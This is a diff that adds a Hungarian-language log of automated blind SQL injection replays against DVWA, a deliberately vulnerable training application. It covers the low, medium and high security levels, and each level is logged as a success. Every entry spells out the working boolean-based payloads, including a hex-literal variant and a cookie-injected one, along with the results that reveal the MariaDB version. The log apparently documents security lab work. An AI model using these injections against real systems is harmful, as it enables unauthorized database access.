@@ -1,0 +1,13 @@
+2026-11-27T13:50:08Z === BLIND SQLi VISSZAJÁTSZÁS: LOW (3. kör) ===
+2026-11-27T13:50:08Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:50:14Z   -> low | SQL Injection (Blind): Boolean-alapú vak SQLi (GET)
+2026-11-27T13:50:17Z      [SIKER] 2.8 s, 8 kérés | 1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:50:17Z === BLIND SQLi VISSZAJÁTSZÁS: MEDIUM (3. kör) ===
+2026-11-27T13:50:18Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:50:24Z   -> medium | SQL Injection (Blind): Boolean vak SQLi, numerikus, hex literál (POST lista)
+2026-11-27T13:50:27Z      [SIKER] 2.7 s, 6 kérés | 1 AND 1=1 -> exists; 1 AND 1=2 -> MISSING; 1 AND SUBSTRING(VERSION(),1,2)=0x3131 -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:50:27Z === BLIND SQLi VISSZAJÁTSZÁS: HIGH (3. kör) ===
+2026-11-27T13:50:27Z   restore OK (original-dvwa.sql) users	5 guestbook	1
+2026-11-27T13:50:34Z   -> high | SQL Injection (Blind): Boolean vak SQLi a cookie-input.php által beállított 'id' sütiben
+2026-11-27T13:50:41Z      [SIKER] 6.9 s, 10 kérés | 1' AND 1=1# -> exists; 1' AND 1=2# -> MISSING; 1' AND SUBSTRING(VERSION(),1,2)='11'# -> exists => igaz/hamis különbség + MariaDB főverzió (11) kiolvasva
+2026-11-27T13:50:42Z BLIND SQLi VISSZAJÁTSZÁS KÉSZ
